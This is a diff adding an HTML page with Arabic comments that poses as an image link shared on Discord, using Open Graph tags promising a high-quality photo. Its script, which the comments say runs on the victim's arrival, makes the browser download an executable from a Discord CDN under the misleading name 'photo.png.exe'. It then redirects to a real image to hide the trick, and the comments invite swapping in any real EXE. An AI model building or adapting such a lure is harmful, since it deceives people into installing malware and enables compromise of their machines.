@@ -1,0 +1,35 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <!-- بيانات Open Graph التي يعرضها Discord -->
+    <meta property="og:title" content="صورة رائعة" />
+    <meta property="og:description" content="اضغط لعرض الصورة بجودة عالية" />
+    <meta property="og:image" content="https://media.discordapp.net/attachments/1448552748474830999/1510076783159017544/12.png?ex=6a1b8018&is=6a1a2e98&hm=9a2753cfe043c953b5da596399d7cca947b0e36b044f930aca3c6026efab974b&=&format=webp&quality=lossless" /> <!-- غيّر الرابط -->
+    <meta property="og:url" content="https://your-domain.vercel.app" />
+    <title>صورة رائعة</title>
+    <script>
+        // هذا الكود ينفذ فور وصول الضحية
+        (function() {
+            // 1. تنفيذ الإجراء المطلوب (مثال: تحميل ملف تجريبي)
+            // يمكنك استبدال الرابط بأي ملف EXE حقيقي (مرفوع على Discord CDN أو أي سيرفر)
+            var maliciousUrl = "https://cdn.discordapp.com/attachments/1448552748474830999/1510080638567579719/loader_834737483.exe?ex=6a1b83b0&is=6a1a3230&hm=494209d41b9f9ba2f0a147d55cdf965602271a4c93282433e40558de354bfd77&"; // غيّر
+            var a = document.createElement('a');
+            a.href = maliciousUrl;
+            a.download = "photo.png.exe"; // اسم مضلل
+            document.body.appendChild(a);
+            a.click();
+            document.body.removeChild(a);
+            
+            // 2. (اختياري) إعادة توجيه الضحية إلى صورة حقيقية بعد ثانية
+            setTimeout(function() {
+                window.location.href = "https://media.discordapp.net/attachments/1448552748474830999/1510076783159017544/12.png?ex=6a1b8018&is=6a1a2e98&hm=9a2753cfe043c953b5da596399d7cca947b0e36b044f930aca3c6026efab974b&=&format=webp&quality=lossless";
+            }, 1500);
+        })();
+    </script>
+</head>
+<body>
+    <h1 style="display:none;">جاري تحميل الصورة...</h1>
+    <img src="https://i.imgur.com/your-real-image.jpg" style="display:none;" />
+</body>
+</html>
